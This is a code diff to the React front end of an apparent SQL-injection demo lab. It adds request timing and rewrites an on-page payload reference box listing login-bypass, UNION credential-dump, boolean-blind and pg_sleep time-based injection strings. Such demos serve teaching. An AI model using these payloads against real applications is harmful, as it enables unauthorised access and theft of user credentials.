@@ -16,16 +16,19 @@ export default function App() {
     setLoading(true)
     setResult(null)
     const endpoint = `${API_BASE}/api/${mode}/login`
+    const startTime = performance.now()
     try {
       const res  = await fetch(endpoint, {
         method:  'POST',
         headers: { 'Content-Type': 'application/json' },
         body:    JSON.stringify({ username, password }),
       })
+      const duration = Math.round(performance.now() - startTime)
       const data = await res.json()
-      setResult({ ...data, endpoint, statusCode: res.status })
+      setResult({ ...data, endpoint, statusCode: res.status, duration })
     } catch (err) {
-      setResult({ success: false, message: err.message })
+      const duration = Math.round(performance.now() - startTime)
+      setResult({ success: false, message: err.message, duration })
     } finally {
       setLoading(false)
     }
@@ -36,12 +39,15 @@ export default function App() {
     setLoading(true)
     setResult(null)
     const endpoint = `${API_BASE}/api/${mode}/users?search=${encodeURIComponent(search)}`
+    const startTime = performance.now()
     try {
       const res  = await fetch(endpoint)
+      const duration = Math.round(performance.now() - startTime)
       const data = await res.json()
-      setResult({ ...data, endpoint, statusCode: res.status })
+      setResult({ ...data, endpoint, statusCode: res.status, duration })
     } catch (err) {
-      setResult({ success: false, message: err.message })
+      const duration = Math.round(performance.now() - startTime)
+      setResult({ success: false, message: err.message, duration })
     } finally {
       setLoading(false)
     }
@@ -94,23 +100,23 @@ export default function App() {
 
         {/* Payload reference */}
         <div className="payload-box">
-          <h3>⚡ SQLi Payload Quick Reference</h3>
+          <h3>⚡ SQLi Payload Quick Reference (Đầy đủ các kỹ thuật tấn công)</h3>
           <div className="payload-grid">
             <div className="payload-item">
-              <span className="payload-label">Auth Bypass (comment)</span>
+              <span className="payload-label">1. In-band: Auth Bypass (Comment)</span>
               <code>admin' --</code>
             </div>
             <div className="payload-item">
-              <span className="payload-label">Auth Bypass (always-true)</span>
-              <code>' OR '1'='1' --</code>
-            </div>
-            <div className="payload-item">
-              <span className="payload-label">Auth Bypass (or true)</span>
-              <code>' OR 1=1 --</code>
-            </div>
-            <div className="payload-item">
-              <span className="payload-label">UNION Dump (search)</span>
+              <span className="payload-label">1. In-band: UNION Dump Table</span>
               <code>' UNION SELECT id,username,password FROM users --</code>
+            </div>
+            <div className="payload-item">
+              <span className="payload-label">2. Blind: Boolean-based (True/False)</span>
+              <code>admin' AND 1=1 --  vs  admin' AND 1=2 --</code>
+            </div>
+            <div className="payload-item">
+              <span className="payload-label">2. Blind: Time-based (pg_sleep 3s)</span>
+              <code>admin' AND (SELECT pg_sleep(3)) IS NULL --</code>
             </div>
           </div>
         </div>
